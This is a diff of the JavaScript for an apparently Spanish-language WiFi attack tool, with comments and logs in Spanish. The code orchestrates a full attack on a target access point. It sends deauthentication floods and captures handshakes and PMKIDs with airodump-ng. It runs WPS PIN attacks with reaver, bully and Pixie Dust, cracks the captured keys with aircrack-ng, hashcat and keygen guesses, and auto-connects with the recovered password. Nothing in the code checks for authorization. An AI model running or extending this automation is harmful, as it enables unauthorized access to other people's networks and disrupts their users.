-    let materialAttempts = 0;
-    let noEffectStreak = parseInt(window._aicNoEffectStreak, 10) || 0; // 1.0.107: persiste tras pausa/reanudación
-    let waitLogged = false;
-    try {
-      while (!window._aicHuntStopRequested && window._autoHunt) {
-        // Cambio de objetivo durante la pausa/captura: no seguir contra el anterior.
-        const t = window._aicHuntTarget;
-        if (t && String(t.bssid).toUpperCase() !== String(bssid).toUpperCase()) break;
-        // Esperar a que se libere el device NO cuenta como intento (medido: la
-        // espera por _aicBusy no debe gastar los maxAttempts).
-        if (window._aicBusy) {
-          if (!waitLogged) { log('[cazador-aic] esperando a que termine la captura en curso (no cuenta como intento)…', 'info'); waitLogged = true; }
-          await sleep(500); continue; // no pisar otra captura
-        }
-        waitLogged = false;
-        if (window._aicCancelRequested || window._aicHuntStopRequested) break;
-        attempt++;
-        if (attempt > maxAttempts) {
-          if (materialAttempts > 0) {
-            log('[cazador-aic] ' + maxAttempts + ' intentos: material capturado en ' + materialAttempts +
-                ' (EAPOL/.22000) pero el plan no encontró la clave; se para. No es «sin material»: hay hash guardado.', 'warn');
-          } else {
-            log('[cazador-aic] ' + maxAttempts + ' intentos sin material crackeable; se para (no es fallo silencioso). La red no da M1+M2 ni PMKID.', 'warn');
-          }
-          break;
-        }
-        const t0 = Date.now();
-        log('[cazador-aic] intento #' + attempt + (Number.isFinite(maxAttempts) ? '/' + maxAttempts : '') + '… (captura fresca, sin reutilizar la anterior)', 'info');
-        // Latido cada ~10 s: una captura real dura ~75 s y sin esto la consola
-        // parece muerta aunque trabaje (petición del usuario, 2026-12-10).
-        const hb = setInterval(() => {
-          if (window._aicHuntStopRequested) return;
-          // 1.0.111: distinguir fase captura de fase crack (el auto-crack
-          // puede durar 5 min tras terminar la captura; antes el latido
-          // seguía diciendo «scan+deauth» y parecía una captura eterna).
-          const fase = window._aicPhase === 'crack'
-            ? 'fase crack: captura terminada, plan dirigido en curso (auto-crack acotado a 5 min)'
-            : 'rebind WinUSB + scan + deauth + observación; detalle en C:\\Users\\Public\\aic_handshake.log';
-          log('[cazador-aic] intento #' + attempt + ' en curso… ' + Math.round((Date.now() - t0) / 1000) +
-              ' s (' + fase + ')', 'info');
-        }, 10000);
-        let r = null;
-        // 1.0.108: parámetros VARIADOS por intento (antes siempre 8/8/12) y
-        // canal refrescado desde el último scan si el AP se movió de canal.
-        const hv = attempt % 3 === 2 ? { count: 16, observeSecs: 25 }
-          : attempt % 3 === 0 ? { count: 24, scanSecs: 15, observeSecs: 25 } : {};
-        let chNow = channel;
-        try {
-          const nn = (typeof lastNets !== 'undefined' ? lastNets : []).find(x => String(x.bssid || '').toUpperCase() === String(bssid).toUpperCase());
-          if (nn && nn.channel) chNow = nn.channel;
-        } catch (e) { /* sin lista: canal del arranque */ }
-        try { r = await window.runAicHandshake(Object.assign({ bssid, ssid, channel: chNow, forceFresh: true }, hv)); }
-        catch (e) { log('[cazador-aic] ' + e, 'warn'); }
-        finally { clearInterval(hb); }
-        const secs = Math.round((Date.now() - t0) / 1000);
-        const reused = !!(r && /Captura reutilizada/.test(String(r.message || '')));
-        log('[cazador-aic] intento #' + attempt + ' terminado en ' + secs + ' s: ' +
-            (r && r.success ? '✅ material (hash_count=' + (r.hash_count || 0) + ')'
-                            : 'sin material (hash_count=' + ((r && r.hash_count) || 0) + ')') +
-            (reused ? ' · REUTILIZADA — ojo: sin captura nueva' : ' · captura real') + '.', (r && r.success) ? 'ok' : 'warn');
-        if (r && r.success === false && /Ataque bloqueado|sin BSSID válido/i.test(String(r.message || ''))) {
-          window._aicHuntStopRequested = true; // no reintentar si el objetivo es inválido (sin BSSID)
-          break;
-        }
-        if (r && ((r.hash_count || 0) > 0 || r.crack_delegated)) materialAttempts++;
-        if (window._aicHuntStopRequested || !window._autoHunt) break;
-        if (r && r.success) { window._aicNoEffectStreak = 0; log('[cazador-aic] ✅ material crackeable obtenido; se para.', 'ok'); break; }
-        // 1.0.105 tope aprobado: 3 intentos seguidos con el diagnóstico
-        // "deauth sin efecto observado" (reassoc=0) paran el bucle en vez de
-        // martillar el mismo deauth inútil hasta Detener (medido: Livebox #1-#7).
-        if (!r || !r.success) {
-          if (/sin efecto observado/i.test(String((r && r.message) || ''))) {
-            noEffectStreak++;
-            window._aicNoEffectStreak = noEffectStreak; // 1.0.107: persiste tras pausa/reanudación
-            log('[cazador-aic] intento sin efecto observado (deauth sin reassoc): ' + noEffectStreak + '/3 seguidos.', 'warn');
-            if (noEffectStreak >= 3) {
-              window._aicNoEffectStreak = 0;
-              log('[cazador-aic] 3 intentos seguidos con deauth sin efecto (reassoc=0): bucle parado. Revisa PMF del AP/cliente, canal/banda o cliente presente, o pulsa Atacar para reintentar manualmente.', 'warn');
-              break;
-            }
-          } else {
-            noEffectStreak = 0;
-            window._aicNoEffectStreak = 0;
-          }
-        }
-        // pausa interrumpible entre intentos, con backoff suave (no martillar rebinds)
-        pauseMs = Math.min(30000, pauseMs + 1000);
-        if (!window._aicHuntStopRequested && window._autoHunt && attempt < maxAttempts) {
-          log('[cazador-aic] próximo intento en ~' + Math.round(pauseMs / 1000) + ' s (pulsa Detener para parar).', 'info');
-        }
-        const steps = Math.max(1, Math.floor(pauseMs / 100));
-        for (let i = 0; i < steps && !window._aicHuntStopRequested && window._autoHunt; i++) await sleep(100);
-      }
-    } catch (e) { log('[cazador-aic] ' + e, 'warn'); }
-    finally { window._aicHuntActive = false; log('[cazador-aic] cazador AIC detenido.', 'warn'); }
-  })();
-  return true;
-};
+// (startAicHunter: definido más abajo; ruta Linux-only)
 
-window.maybeStartAutoHunt = async function (bssid, ssid, channel) {
-  if (!window._autoHunt || !bssid) return false;
-  if (window._simpleStop) return false; // F3 cont.88: Detener del usuario no se pisa
-  if (window._hunterActive && !window._aicHuntActive) return false; // cazador Npcap ya activo; AIC no bloquea
-  // Ya hay una captura AIC en curso (atacar + auto-caza en el mismo instante):
-  // dos rebinds WinUSB a la vez se pisan y el pcap queda sin generar.
-  if (window._aicHuntActive || window._aicBusy) {
-    // Si es para OTRO objetivo, parar el bucle anterior y reiniciar hacia este.
-    const cur = window._aicHuntTarget;
-    const same = cur && String(cur.bssid).toUpperCase() === String(bssid).toUpperCase();
-    if (same) { log('[auto-caza] ya hay una captura AIC en curso para este objetivo; no se lanza otra en paralelo.', 'warn'); return false; }
-    log('[auto-caza] cambio de objetivo: parando captura AIC anterior y reiniciando hacia ' + bssid + '.', 'warn');
-    window._aicHuntStopRequested = true;
-    window._aicHuntActive = false;
-    window._aicHuntTarget = { bssid, ssid, channel };
-    // pequeña espera interrumpible para que el bucle anterior salga y libere el device
-    const waitUntil = Date.now() + 8000;
-    while (window._aicBusy && !window._aicHuntStopRequested && !window._simpleStop && Date.now() < waitUntil) { await new Promise((r) => setTimeout(r, 200)); }
-  }
-  try {
-    const rep = await window.__invoke('detect_adapters');
-    const roles = window.uifipillPickRoles((rep && rep.adapters) || []);
-    // 1.0.114: misma preferencia que simpleAttack — con AIC presente la
-    // caza va por la AIC (probada) aunque haya monitor; la caza Npcap
-    // exige RT3070 TX preparado.
-    const hasAic = ((rep && rep.adapters) || []).some(a => window.uifipillIsAic(a));
-    if (!roles.monitor || hasAic) {
-      // Sin monitor, la caza con AIC8800D80 ES el handshake de 1 paso: usa un
-      // cliente real si existe (deauth) y si no, la vía clientless (auth+assoc
-      // -> M1/PMKID). Una sola pasada por ataque para no encadenar UACs.
-      const any = roles.any;
-      if (hasAic && ssid && window.channelToFreqMhz(channel)) {
-        window._aicHuntLast = { bssid, t: Date.now() };
-        // `pauseHunterForAttack` puso stop-requested para pausar; aquí reanudar
-        // no es Detener. `_simpleStop` ya se comprobó arriba.
-        window._hunterStopRequested = false;
-        window._aicHuntStopRequested = false;
-        window._aicCancelRequested = false;
-        window._hunterPaused = false;
-        window._hunterPausedAic = false;
-        // Modo automatico: bucle; si no, una sola pasada.
-        if (window._autoHunt) { return window.startAicHunter(bssid, ssid, channel); }
-        log('[auto-caza] AIC8800D80 sin monitor: caza integrada = handshake 1 paso ' +
-            '(cliente real si lo hay; si no, clientless auth+assoc → M1/PMKID).', 'warn');
-        const r = await window.runAicHandshake({ bssid, ssid, channel });
-        return !!(r && r.success);
-      }
-      log('[auto-caza] sin radio monitor (' + (roles.monitorReason || 'sin modo monitor') +
-          '): no se puede capturar EAPOL pasivo. Con AIC8800D80 hace falta SSID y canal.', 'warn');
-      return false;
-    }
-    // `pauseHunterForAttack` puso stop-requested para pausar; no es Detener.
-    window._hunterStopRequested = false;
-    window._aicHuntStopRequested = false;
-    window._hunterPaused = false;
-    window._hunterPausedAic = false;
-    startHunter(bssid, ssid || '', channel || 0);
-    return true;
-  } catch (e) { log('[auto-caza] no se pudo iniciar: ' + e, 'warn'); return false; }
-};
+// Auto-caza Linux: definición canónica al final del IIFE «motor Linux» (sobrescribe si existe).
 
 // 1.0.109: si un result=2 anterior dejó la AIC en WinUSB, detect_adapters
 // no ve NINGÚN adaptador (netsh ciego) y la ruta AIC ni se intentaba:
 // Atacar moría con «sin adaptador» (medido 2026-12-11 12:18). Sin
 // adaptadores visibles se intenta UNA restauración vendor (idempotente;
 // fast-fail en el script si el device no está) y se re-detecta.
-window._ensureAdapterForAttack = async function () {
-  const detect = async () => {
-    try { const rep = await window.__invoke('detect_adapters'); return (rep && rep.adapters) || []; }
-    catch (e) { return []; }
-  };
-  let adapters = await detect();
-  let roles = window.uifipillPickRoles(adapters);
-  if (roles.monitor || roles.any) return { adapters, roles };
-  log('[antena] Sin adaptadores WiFi visibles: posible AIC atrapada en WinUSB tras un restore fallido; restaurando vendor una vez…', 'warn');
-  try {
-    const rr = await window.__invoke('aic_vendor_restore');
-    if (rr && !rr.success) log('[antena] restore vendor: ' + (rr.message || 'sin éxito'), 'warn');
-  } catch (e) { log('[antena] restore vendor: ' + e, 'warn'); }
-  adapters = await detect();
-  roles = window.uifipillPickRoles(adapters);
-  return { adapters, roles };
-};
+// (_ensureAdapterForAttack: definido en el IIFE Linux al final del archivo)
 
 // ── Ataque simple (UI: logs + Atacar/Detener) ───────────────────────────
 window.syncAttackModeUi = function () {
@@ -4155,8 +3812,8 @@ async function resolveTargetClient(bssid, ch, opts = {}) {
 }
 
 window.simpleAttack = async function () {
-  // Snapshot del modo de ataque al CLIC (no releer tras esperas).
-  const attackMode = String((($('attack-mode') || {}).value || 'handshake')).toLowerCase();
+  // Flujo automático (Kali-like): sin modo manual; WPS si aplica, luego handshake+crack.
+  const attackMode = 'auto';
   if (window._simpleOrchestrating) {
     log('El ataque anterior aún está cerrando; se espera (máx 20 s)…', 'warn');
     const t0 = Date.now();
@@ -4176,7 +3833,8 @@ window.simpleAttack = async function () {
   let bssid = String(getSelectedBssid() || '').trim();
   let ssid = String(targetSsid() || '').trim();
   let ch = Number(selectedChannel() || 0) || 0;
-  try { if (window.maybeStartAutoHunt) window.maybeStartAutoHunt(bssid, ssid, ch); } catch (e) {}
+  let cracked = false;
+  try { pauseHunterForAttack(); } catch (e) { /* no bloquear el ataque */ }
   const providedHash = valOrEmpty(($('ultra-hash') || {}).value || '');
   const providedPcap = valOrEmpty(($('convert-native-pcap') || {}).value || '');
   try { // Material provisto
@@ -4192,6 +3850,20 @@ window.simpleAttack = async function () {
     if (!ch) {
       const n = (lastNets||[]).find(x => String(x.bssid||'').toUpperCase()===String(bssid).toUpperCase());
       if (n && n.channel) ch = Number(n.channel)||0;
+    }
+
+    await ensureAppConfig();
+    try {
+      const st = await window.__invoke('linux_engine_status');
+      if (!st || !st.ready) {
+        log('[linux] Motor no listo: ' + ((st && st.message) || 'sin respuesta') + '. Comprueba WSL, USB/IP y antena.', 'error');
+        if (typeof setAttackResultBanner === 'function') setAttackResultBanner('err', 'Motor Linux no disponible');
+        return;
+      }
+      log('[linux] Motor OK: ' + ((st.interfaces || []).join(', ') || st.message || ''), 'info');
+    } catch (e) {
+      log('[linux] No se pudo comprobar el motor: ' + e, 'error');
+      return;
     }
 
     // Material aportado manualmente (hash/pcap) => saltar captura.
@@ -4212,69 +3884,30 @@ window.simpleAttack = async function () {
       }
     }
 
-    // Fase WPS (Linux/reaver/bully) en modo WPS. Si la red no está marcada
-    // como WPS activa, se intenta igual: el modo WPS no depende de la detección.
-    const wpsMode = attackMode === 'wps';
-    if (wpsMode && !window._simpleStop) {
-      const wpsKnown = wpsIsKnownActive(bssid);
-      const wpsLocked = wpsIsLocked(bssid);
-      if (!wpsKnown) log('[WPS] La red no está marcada como WPS activa; se intenta igual (modo WPS).', 'warn');
-      if (wpsLocked) log('[WPS] AP marcado LOCKED; se intenta igual.', 'warn');
-      const pinRaw = valOrEmpty($('mx-pin')?.value || '');
-      const manualPin = /^\d{7,8}$/.test(pinRaw) ? pinRaw : null;
-      if (pinRaw && !manualPin) log('[WPS] PIN de mx-pin invalido (7 u 8 digitos); se ignora.', 'warn');
-      const reaverSecs = linuxSeconds('reaverSeconds', 300);
-      const bullySecs = linuxSeconds('bullySeconds', 300);
-      const attempts = [];
+    const pinRaw = valOrEmpty(($('mx-pin') || {}).value || '');
+    const manualPin = /^\d{7,8}$/.test(pinRaw) ? pinRaw : null;
+    if (pinRaw && !manualPin) log('[WPS] PIN de mx-pin invalido (7 u 8 digitos); se ignora.', 'warn');
+
+    const runWpsSequence = async (shortPhase) => {
+      const { attempts, pbcFirst } = buildLinuxWpsAttempts({ manualPin, shortPhase });
+      return runLinuxWpsPhase({ bssid, ssid, ch, attempts, pbcFirst });
+    };
+
+    // 1.0.160: la red con WPS activo conocido va DIRECTO a handshake (sin
+    // fase WPS/reaver/pixie); solo lanza WPS con PIN manual o sin WPS medido.
+    const autoReaver = window._appConfig?.linux?.autoReaver !== false;
+    if (autoReaver && !providedHash && !providedPcap && !window._simpleStop) {
       if (manualPin) {
-        attempts.push({ tool: 'reaver', pin: manualPin, pixie: false, seconds: reaverSecs, label: `Reaver PIN manual ${manualPin}` });
-        attempts.push({ tool: 'reaver', pin: manualPin, pixie: true, seconds: reaverSecs, label: `Reaver PIN manual ${manualPin} + Pixie` });
-        attempts.push({ tool: 'bully', pin: manualPin, pixie: false, seconds: bullySecs, label: `Bully PIN manual ${manualPin}` });
+        log('[WPS] PIN manual: fase WPS antes de handshake.', 'info');
+        const pre = await runWpsSequence(true);
+        if (pre.cracked) { cracked = true; return; }
+        if (window._simpleStop) return;
+      } else if (wpsIsKnownActive(bssid)) {
+        log('[WPS] Red con WPS activo conocido: directo a captura handshake (sin fase WPS).', 'info');
       } else {
-        attempts.push({ tool: 'reaver', pin: null, pixie: true, seconds: reaverSecs, label: 'Reaver Pixie Dust' });
-        attempts.push({ tool: 'reaver', pin: null, pixie: false, seconds: reaverSecs, label: 'Reaver PIN sin Pixie (2a pasada)' });
-        attempts.push({ tool: 'bully', pin: null, pixie: false, seconds: bullySecs, label: 'Bully online' });
-      }
-      let wpsGot = false;
-      for (const at of attempts) {
-        if (window._simpleStop || wpsGot) break;
-        const toolLabel = at.tool === 'bully' ? 'bully' : 'reaver';
-        log(`[WPS] (Linux) ${toolLabel} ${at.label} contra ${ssid||bssid} CH${ch||'?'}…`, 'warn');
-        updateProgress && updateProgress(10, `WPS Linux (${toolLabel}): ${at.label}…`);
-        try {
-          const wr = at.tool === 'bully'
-            ? await window.__invoke('linux_bully_auto', { bssid, channel: ch || 0, pin: at.pin, pixie: at.pixie, seconds: at.seconds })
-            : await window.__invoke('linux_reaver_auto', { bssid, channel: ch || 0, pin: at.pin, pixie: at.pixie, seconds: at.seconds });
-          try { if (wr && wr.output) renderWpsResult(wr.output); } catch (e) { /* panel best-effort */ }
-          if (wr && wr.pin) {
-            const pinEl = $('mx-pin');
-            if (pinEl && !pinEl.value) pinEl.value = wr.pin;
-          }
-          if (wr && (wr.psk || wr.pin)) {
-            log('[WPS] ' + (wr.message || 'PIN/PSK obtenidos'), 'ok');
-            if (wr.psk) {
-              try { await window.__invoke('wifi_connect', { ssid, password: wr.psk, bssid }); } catch (e) { /* best-effort */ }
-              if (typeof setAttackResultBanner === 'function') setAttackResultBanner('ok', 'PSK recuperada por WPS (Linux): ' + wr.psk);
-              try { flowResult('PSK recuperada por WPS (Linux): ' + wr.psk); } catch (e) {}
-              window._simpleOrchestrating = false;
-              return;
-            }
-            wpsGot = true;
-          } else {
-            log(`[WPS] Sin PIN/PSK (${at.label}): ` + (wr?.message || 'sin resultado'), 'warn');
-          }
-        } catch (e) {
-          log(`[WPS] ${toolLabel} Linux fallo (${at.label}): ` + e, 'warn');
-        }
-      }
-      if (!window._simpleStop) {
-        log('[WPS] Modo solo-WPS terminado.', 'warn');
-        return;
+        log('[WPS] Sin WPS activo (o no medido): se va directo a captura handshake.', 'info');
       }
     }
-
-    if (attackMode === 'wps') return;
-
     // Asegurar hash por captura Linux si no hay.
     // 1.0.153: cliente dirigido desde cache/pasada corta + hasta 3 rondas
     // (dirigido a cliente(s), luego broadcast) conservando el ultimo pcap.
@@ -4288,15 +3921,18 @@ window.simpleAttack = async function () {
       await resolveTargetClient(bssid, ch);
       if (window._simpleStop) { log('[ataque] Detenido antes de capturar.', 'warn'); return; }
       const clients = cachedClientsForTarget(bssid);
+      const secDir = captureRoundSeconds('directed', 75);
+      const secBc = captureRoundSeconds('broadcast', 90);
+      const secBcRetry = captureRoundSeconds('broadcastRetry', 75);
       const rounds = [];
       if (clients.length) {
-        rounds.push({ client: clients[0], seconds: 75, label: 'dirigido ' + clients[0] });
-        if (clients.length > 1) rounds.push({ client: clients[1], seconds: 75, label: 'dirigido ' + clients[1] });
-        rounds.push({ client: null, seconds: 90, label: 'broadcast' });
+        rounds.push({ client: clients[0], seconds: secDir, label: 'dirigido ' + clients[0] });
+        if (clients.length > 1) rounds.push({ client: clients[1], seconds: secDir, label: 'dirigido ' + clients[1] });
+        rounds.push({ client: null, seconds: secBc, label: 'broadcast' });
       } else {
-        rounds.push({ client: null, seconds: 90, label: 'broadcast' });
-        rounds.push({ client: null, seconds: 75, label: 'broadcast (ronda 2)' });
-        rounds.push({ client: null, seconds: 75, label: 'broadcast (ronda 3)' });
+        rounds.push({ client: null, seconds: secBc, label: 'broadcast' });
+        rounds.push({ client: null, seconds: secBcRetry, label: 'broadcast (ronda 2)' });
+        rounds.push({ client: null, seconds: secBcRetry, label: 'broadcast (ronda 3)' });
       }
       log(`[captura] (Linux) airodump-ng + deauth contra ${ssid||bssid} CH${ch}: ${rounds.length} ronda(s), ${clients.length} cliente(s) medido(s).`, 'warn');
       let lastPcap = '';
@@ -4343,46 +3979,87 @@ window.simpleAttack = async function () {
     }
 
     if (!hashPath) throw new Error('No hay hash .22000 para crackear.');
-    updateProgress && updateProgress(65, 'Crack (hashcat Windows)…');
 
-    // Crack plan (Windows GPU) - se mantiene.
-    const planReq = {
-      hashPath,
-      ssid: ssid || null,
-      bssid: bssid || null,
-      mode: 'auto',
-      maxSeconds: 0,
-    };
-    let cracked = false;
-    try {
-      const plan = await window.__invoke('crack_plan_preview', planReq);
-      log('[crack] Plan: ' + (plan?.summary || 'listo'), 'info');
-      const run = await window.__invoke('crack_plan_run_bg', planReq);
-      if (run && run.job_id) {
-        // esperar al watcher existente
-        const done = await (typeof waitForAttack === 'function' ? waitForAttack('crack_plan', 0) : Promise.resolve({success:false,message:'sin waiter'}));
-        cracked = !!(done && (done.cracked || done.success && String(done.message||'').toLowerCase().includes('crack')));
-        log('[crack] ' + (done?.message || (cracked ? 'Clave encontrada' : 'Sin clave')), cracked ? 'ok' : 'warn');
-      } else {
-        log('[crack] No se pudo iniciar el plan: ' + (run?.message || 'sin detalle'), 'warn');
-      }
-    } catch (e) {
-      log('[crack] Plan no disponible: ' + e + ' — probando crack_custom si existe.', 'warn');
+    const crackEngine = String((window._appConfig && window._appConfig.linux && window._appConfig.linux.crackEngine) || 'auto').toLowerCase();
+    const pcapForCrack = window._ultraPcapLast || providedPcap || '';
+
+    // Opción Kali-like: probar aircrack-ng en Linux (handshake en pcap) antes de hashcat Windows.
+    if (!cracked && !window._simpleStop && crackEngine !== 'hashcat' && pcapForCrack) {
+      updateProgress && updateProgress(65, 'Crack (aircrack-ng Linux).');
+      log('[crack] Motor Linux: aircrack-ng (pcap=' + pcapForCrack + ')', 'info');
       try {
-        const wl = (window.getSelectedWordlist && window.getSelectedWordlist()) || undefined;
-        const r = await window.__invoke('crack_custom', { hashPath, mode: '0', wordlist: wl, rule: null, mask: null, session: null });
-        cracked = !!(r && r.success);
-      } catch (e2) { log('[crack] ' + e2, 'warn'); }
+        const wlWin = (window.getSelectedWordlist && window.getSelectedWordlist()) || (window._appConfig?.linux?.wordlist || '');
+        const wl = (wlWin && String(wlWin).trim()) ? String(wlWin).trim() : undefined;
+        const crackSecs = Math.max(30, Math.min(3600, parseInt(window._appConfig?.linux?.crackSeconds, 10) || 300));
+        log('[crack] aircrack-ng wordlist=' + (wl || '(auto WSL)') + ' timeout=' + crackSecs + 's', 'info');
+        const cr = await window.__invoke('linux_crack_aircrack', {
+          pcapPath: pcapForCrack,
+          bssid,
+          wordlist: wl,
+          seconds: crackSecs,
+        });
+        if (cr && cr.output) logToolOutput('aircrack-ng', cr.output);
+        if (cr && cr.wordlist) log('[crack] wordlist usada (WSL): ' + cr.wordlist, 'info');
+        if (cr && cr.found && cr.password) {
+          cracked = true;
+          log('[crack] ✅ KEY FOUND (aircrack-ng): ' + cr.password, 'ok');
+          if (typeof setAttackResultBanner === 'function') setAttackResultBanner('ok', 'Clave encontrada: ' + cr.password);
+        } else {
+          log('[crack] aircrack-ng: ' + ((cr && cr.message) || 'sin clave') + ' — fallback a hashcat Windows.', 'warn');
+        }
+      } catch (e) {
+        log('[crack] aircrack-ng no disponible: ' + e + ' — fallback a hashcat Windows.', 'warn');
+      }
     }
 
-    if (cracked) {
-      if (typeof setAttackResultBanner === 'function') setAttackResultBanner('ok', 'Clave encontrada (ver .cracked).');
-      updateProgress && updateProgress(100, 'Clave encontrada');
-      return;
+    // Fallback / PMKID: hashcat Windows (plan acotado).
+    if (!cracked && !window._simpleStop) {
+      updateProgress && updateProgress(72, 'Crack (hashcat Windows).');
+      const planArgs = crackPlanInvokeArgs(hashPath, ssid, bssid, { bounded: true });
+      const crackAttackId = 'crack_plan';
+      try {
+        const plan = await window.__invoke('crack_plan_preview', planArgs);
+        const stageN = (plan && plan.stages && plan.stages.length) || 0;
+        log('[crack] Plan hashcat: ' + (stageN ? stageN + ' etapa(s)' : (plan?.summary || 'listo')), 'info');
+        currentAttackId = crackAttackId;
+        const doneP = waitForAttack(crackAttackId, 5 * 60 * 1000);
+        const run = await window.__invoke('crack_plan_run_bg', planArgs);
+        if (!run || run.error) {
+          log('[crack] No se pudo iniciar el plan: ' + (run?.message || run?.error || 'sin detalle'), 'warn');
+        } else {
+          const done = await doneP;
+          if (done && done.timeout) {
+            const drainedP = waitForAttack(crackAttackId, 60000);
+            try { await window.__invoke('crack_plan_cancel'); } catch (e) { /* cancel */ }
+            await drainedP;
+            log('[crack] Plan cortado tras 5 min (límite de la pasada).', 'warn');
+          } else {
+            const p = (done && done.p) || {};
+            cracked = !!p.success;
+            if (cracked) {
+              const m = String(p.stdout || '').match(/CRACKED:\s*([^\r\n]+)/);
+              const keyLine = m ? m[1].trim() : 'Clave encontrada (ver .cracked)';
+              log('[crack] ? ' + keyLine, 'ok');
+              if (typeof setAttackResultBanner === 'function') setAttackResultBanner('ok', 'Clave encontrada: ' + keyLine);
+            } else {
+              log('[crack] Plan terminado sin clave: ' + String((p.stdout || p.message || 'sin detalle')).split('\n')[0], 'warn');
+            }
+          }
+        }
+      } catch (e) {
+        log('[crack] Plan no disponible: ' + e + ' - probando crack_custom si existe.', 'warn');
+        try {
+          const wl = (window.getSelectedWordlist && window.getSelectedWordlist()) || undefined;
+          const r = await window.__invoke('crack_custom', {
+            hashFile: hashPath, attack: 0, wordlist: wl, rule: null, mask: null, session: null,
+          });
+          cracked = !!(r && r.success);
+        } catch (e2) { log('[crack] ' + e2, 'warn'); }
+      }
     }
 
-    // Keygen fallback (local)
-    if (!window._simpleStop) {
+    // Keygen fallback (local) solo si no se ha encontrado ya la clave.
+    if (!cracked && !window._simpleStop) {
       log('[keygen] Probando keygen local (sin RF)…', 'info');
       try {
         const kg = await window.__invoke('keygen_detect', { ssid: ssid || '', bssid: bssid || '' });
@@ -4403,16 +4080,45 @@ window.simpleAttack = async function () {
       } catch (e) { log('[keygen] ' + e, 'warn'); }
     }
 
-    if (typeof setAttackResultBanner === 'function') setAttackResultBanner('warn', 'Sin clave. Hash/captura conservados para reintentar.');
-    log('[ataque] Sin hash crackeable o sin clave encontrada. Material conservado.', 'warn');
+    if (!cracked && !window._simpleStop) {
+      if (typeof setAttackResultBanner === 'function') setAttackResultBanner('warn', 'Sin clave. Hash/captura conservados para reintentar.');
+      log('[ataque] Sin hash crackeable o sin clave encontrada. Material conservado.', 'warn');
+    }
   } catch (e) {
     log('[ataque] Error: ' + e, 'error');
     if (typeof setAttackResultBanner === 'function') setAttackResultBanner('err', 'Error: ' + e);
   } finally {
-    if (currentAttackId === 'simple_attack') currentAttackId = null;
-    try { setAttackRunning(false); } catch (e) {}
+    const stopped = !!window._simpleStop;
     window._simpleOrchestrating = false;
+    if (currentAttackId === 'simple_attack' || currentAttackId === 'crack_plan') currentAttackId = null;
+    try { setAttackRunning(false); } catch (e) {}
+    const noEffectCap = !cracked && !stopped && (parseInt(window._aicNoEffectStreak, 10) || 0) >= 3;
+    const postAttack = afterAttackPlan({ cracked, stopped, noEffectCap, attackMode });
+    try {
+      if (postAttack === 'wps-only') {
+        log('[WPS] Modo solo WPS: no se lanza ni se reanuda el cazador automático tras el intento WPS. Usa Normal si quieres captura/handshake.', 'info');
+        window._hunterPaused = false;
+        window._hunterPausedAic = false;
+        clearScheduledResume();
+      } else if (postAttack === 'start-auto-hunt') {
+        if (bssid && window._autoHunt) {
+          const started = await window.maybeStartAutoHunt(bssid, ssid, ch);
+          if (started) log('[auto-caza] cazador Linux en bucle: captura + deauth hasta material o Detener.', 'ok');
+        }
+      } else if (postAttack === 'no-effect-cap') {
+        log('[auto-caza] ' + (window._aicNoEffectStreak || 3) + ' intentos seguidos sin efecto: no se lanza el cazador en bucle. Pulsa Atacar para reintentar.', 'warn');
+        window._hunterPaused = false;
+        window._hunterPausedAic = false;
+        clearScheduledResume();
+      } else {
+        resumeHunterIfPaused();
+      }
+    } catch (e) { log('[auto-caza] post-ataque: ' + e, 'warn'); }
     window._simpleStop = false;
+    log(cracked
+      ? '✅ Ataque finalizado: clave/PSK obtenida (ver logs/.cracked).'
+      : (stopped ? '⏹ Ataque detenido.' : '[ataque] Finalizado. Revisa los logs.'),
+      cracked ? 'ok' : (stopped ? 'warn' : 'info'));
   }
 };
 
@@ -4832,6 +4538,9 @@ function showProgress(show = true) {
     // plegó. Antes nadie mostraba #live-cv (tenía display:none inline), así que
     // la «salida en vivo» era una zona invisible de la UI.
     _liveBuf = '';
+    _linuxScreenMode = false;
+    _linuxScreenBuf = '';
+    _linuxScreenLastTs = 0;
     const cv = $('live-cv');
     if (cv) {
       cv.style.display = liveVisible ? 'block' : 'none';
@@ -4864,6 +4573,9 @@ window.toggleLive = function () {
 // pendiente se volcaba en el siguiente evento, así que «Limpiar» parecía no hacer nada).
 window.clearLive = function () {
   _liveBuf = '';
+  _linuxScreenMode = false;
+  _linuxScreenBuf = '';
+  _linuxScreenLastTs = 0;
   const cv = $('live-cv');
   if (cv) cv.textContent = '─ Salida en tiempo real (stdout/stderr del ataque) ─';
 };
@@ -5098,6 +4810,10 @@ window.wslShow = async function (tag, p) {
 // attack-progress desde dentro de WSL2: la salida de hcxdumptool/airodump/
 // aireplay se ve EN VIVO en el panel del tab Ataque.
 async function invokeWslStream(cmd, args) {
+  if (String(cmd || '').startsWith('wsl_') && /stream|deauth|pmkid|airodump/i.test(cmd)) {
+    log('[blocked] Stream/receta WSL legacy retirada: Atacar/captura usan el motor Linux (linux_*).', 'warn');
+    return false;
+  }
   if (attackIsBusy()) { log(`⚠️ Ya hay un ataque en curso; deténlo antes.`, 'warn'); return false; }
   log(`>>> WSL2 (streaming): ${cmd} ${JSON.stringify(args)}`, 'info');
   setAttackRunning(true, 'WSL2: ' + cmd.replace('wsl_', '').replace('_stream', '') + ' en curso…');
@@ -5122,16 +4838,15 @@ async function invokeWslStream(cmd, args) {
 }
 
 window.wslStreamPmkid = function () {
-  const ch = selectedChannel();
-  return invokeWslStream('wsl_pmkid_stream', { iface: 'wlan0', channel: ch, durationSecs: 60 });
+  log('[linux] PMKID/handshake: usa Atacar (Normal) o doWslPmkid — motor linux_capture_pcap.', 'info');
+  return window.doWslPmkid();
 };
 window.wslStreamAirodump = function () {
-  const ch = selectedChannel();
-  return invokeWslStream('wsl_airodump_stream', { iface: 'wlan0', channel: ch, durationSecs: 30 });
+  log('[linux] airodump: redirige a linux_clients_scan…', 'info');
+  return window.doWslAirodump();
 };
 window.wslStreamDeauth = function () {
-  const bssid = getSelectedBssid(); if (!bssid) return;
-  return invokeWslStream('wsl_deauth_stream', { iface: 'wlan0', bssid, count: 10, channel: selectedChannel() });
+  return window.doWslDeauth();
 };
 
 window.doWslHealth = async function () {
@@ -5154,24 +4869,39 @@ window.doWslHealth = async function () {
 };
 window.doWslPmkid = async function () {
   const t = window.wslTarget();
-  log(`>>> WSL2: PMKID ${t.channel} 60s…`, 'info');
-  await window.wslShow('pmkid', window.__invoke('wsl_pmkid_capture', { iface: 'wlan0', channel: t.channel, durationSecs: 60 }));
+  const bssid = t.bssid || (typeof getSelectedBssid === 'function' ? getSelectedBssid() : '');
+  if (!bssid || !t.channel) { log('PMKID/captura Linux: indica BSSID y canal (panel WSL u objetivo).', 'warn'); return; }
